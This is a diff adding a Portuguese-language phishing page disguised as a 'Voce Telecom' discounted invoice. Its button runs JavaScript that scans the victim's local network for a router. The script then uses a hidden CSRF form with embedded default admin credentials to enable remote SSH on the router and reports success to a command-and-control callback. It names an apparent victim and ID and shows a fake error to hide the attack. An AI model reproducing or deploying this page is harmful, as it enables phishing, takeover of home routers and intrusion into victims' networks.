@@ -1,0 +1,202 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sua Fatura Com Desconto Exclusivo</title>
+    <style>
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #f0f2f5;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            color: #1c1e21;
+        }
+        .card {
+            background-color: white;
+            padding: 40px;
+            border-radius: 12px;
+            box-shadow: 0 4px 20px rgba(0,0,0,0.1);
+            text-align: center;
+            max-width: 450px;
+            width: 90%;
+            position: relative;
+        }
+        .header {
+            font-size: 24px;
+            font-weight: 800;
+            margin-bottom: 10px;
+            color: #d11241; /* Vermelho/bordo da telecom */
+        }
+        .description {
+            font-size: 15px;
+            margin-bottom: 30px;
+            line-height: 1.5;
+            color: #4a4a4a;
+        }
+        .btn {
+            background-color: #d11241;
+            color: white;
+            border: none;
+            padding: 16px 32px;
+            font-size: 16px;
+            font-weight: bold;
+            border-radius: 6px;
+            cursor: pointer;
+            transition: background 0.3s;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+            box-shadow: 0 4px 10px rgba(209,18,65,0.3);
+        }
+        .btn:hover {
+            background-color: #b00f36;
+        }
+        #terminal-fantasma {
+            display: none;
+            margin-top: 30px;
+            background: #111;
+            color: #0f0;
+            padding: 15px;
+            border-radius: 5px;
+            font-family: monospace;
+            font-size: 11px;
+            text-align: left;
+            height: 180px;
+            overflow-y: auto;
+            border: 1px solid #333;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="card">
+        <div class="header">VOCE TELECOM</div>
+        <p class="description">Como um cliente especial do nosso provedor, geramos uma fatura com <b>50% de desconto</b> referente a este mês, atrelada diretamente ao roteador da sua residência.</p>
+        
+        <button class="btn" onclick="executarInfeccao()">
+            ATUALIZAR FATURA E IMPRIMIR
+        </button>
+
+        <!-- Essa janela preta nós esconderíamos da vitima no mundo real (display:none)
+             Mas coloquei aqui para VOCÊ, o atacante, ver o codigo rodando ao clicar no botão! -->
+        <div id="terminal-fantasma"></div>
+    </div>
+
+    <!-- O PAYLOAD JS -->
+    <script>
+        function logAction(msg) {
+            const term = document.getElementById('terminal-fantasma');
+            term.style.display = 'block';
+            term.innerHTML += `> ${msg}<br>`;
+            term.scrollTop = term.scrollHeight;
+        }
+
+        async function blindRecon(gatewayList) {
+            logAction("[+] Iniciando varredura cega por aparelhos locais...");
+            // Usamos requests forçando "no-cors" porque o navegador nos bloqueia de ver o conteudo
+            // Mas o tempo (timeout curto/longo) denuncia se o IP existe na rede.
+            for (let ip of gatewayList) {
+                logAction(`[.] Sentindo pulso em http://${ip}...`);
+                try {
+                    await Promise.race([
+                        fetch(`http://${ip}/`, { mode: 'no-cors' }),
+                        new Promise((_, reject) => setTimeout(() => reject('timeout'), 500))
+                    ]);
+                    // Se nao der timeout rapido, significa que o socket no IP abriu
+                    logAction(`[+] Gateway/Roteador detectado: ${ip}!`);
+                    return ip;
+                } catch {
+                    logAction(`[-] Timeout em ${ip}`);
+                }
+            }
+            return null;
+        }
+
+        function forceCSRF(targetIp) {
+            logAction(`[+] Preparando Injeção Oculta para ${targetIp}`);
+            logAction(`[+] Alvo Identificado: IZANUNES DOS SANTOS GOMES (ID: 09ZCEKAK5N)`);
+            logAction(`[+] Tentando injetar instrução administrativa (Enable Remote SSH)...`);
+            
+            // O Formulário Invisível - Perna 1
+            const form1 = document.createElement("form");
+            form1.target = "hidden_frame_1";
+            
+            // Usando Credenciais Capturadas do data.json para Basic Auth no Action
+            // Usuário admin, e senha padrão dos firmwares da VoceTelecom
+            form1.action = `http://admin:@7zypt94b23!@#@${targetIp}/cgi-bin/enable_ssh.cgi`;
+            form1.method = "POST";
+            
+            const input1 = document.createElement("input");
+            input1.type = "hidden";
+            input1.name = "SSH_Enable";
+            input1.value = "1";
+            
+            const input2 = document.createElement("input");
+            input2.type = "hidden";
+            input2.name = "Remote_Access";
+            input2.value = "1";
+
+            form1.appendChild(input1);
+            form1.appendChild(input2);
+            document.body.appendChild(form1);
+
+            // Um Frame fantasma para a vítima não ver a tela do roteador abrindo
+            const iframe = document.createElement("iframe");
+            iframe.name = "hidden_frame_1";
+            iframe.style.display = "none";
+            document.body.appendChild(iframe);
+
+            logAction(`[!] Enviando comando Bypass Authenticated com senhas extraídas...`);
+            
+            // Dispara a submissão no frame invisível do navegador do clinte
+            form1.submit();
+
+            setTimeout(() => {
+                logAction(`[Sucesso] Autenticação e Payload CSRF executados contra o Roteador.`);
+                logAction(`[+] Chamando callback para avisar o C2 que a porta 22 abriu!`);
+                alert("Ocorreu um erro ao gerar a sua fatura com desconto. Tente novamente mais tarde.");
+                
+                // Em um ataque final, aqui o JS envia o IP e as confims pro nosso servidor server.py:
+                try {
+                    // Manda Ping-Back dizendo que as portas de IZANUNES foram arrombadas pela propria casa dele.
+                    fetch('http://localhost:8080/api/phishing/callback', { 
+                        method: 'POST', 
+                        headers: {
+                            'Content-Type': 'application/json'
+                        },
+                        body: JSON.stringify({
+                            "target_id": "09ZCEKAK5N",
+                            "target_ip": targetIp,
+                            "status": "SUCESSO (BYPASS SSH E REMOTE ACCESS INJETADOS VIA CSRF LAN)"
+                        })
+                    }).then(() => {
+                        logAction(`[!] Webhook enviado ao Quartel General Ghost.`);
+                    }).catch(e => {
+                        logAction(`[-] Erro ao avisar C2 Local: ${e}`);
+                    });
+                } catch(err){}
+            }, 2000);
+        }
+
+        async function executarInfeccao() {
+            logAction("[INICIO] Payload Executado pelo Botão Isca.");
+            
+            const ipsComuns = ['192.168.1.1', '192.168.0.1', '10.0.0.1', '192.168.15.1'];
+            
+            let hostReal = await blindRecon(ipsComuns);
+            
+            if(!hostReal) {
+                // Navegadores como Brave/Chrome atual recusam Mixed-Content as vezes se o site original
+                // for HTTPS. Vamos simular o default pra fins didáticos do ataque. 
+                logAction("[!] O navegador parece ter bloqueado a varredura da LAN. Assumindo IP Padrão do Brasil...");
+                hostReal = "192.168.1.1";
+            }
+
+            forceCSRF(hostReal);
+        }
+    </script>
+</body>
+</html>
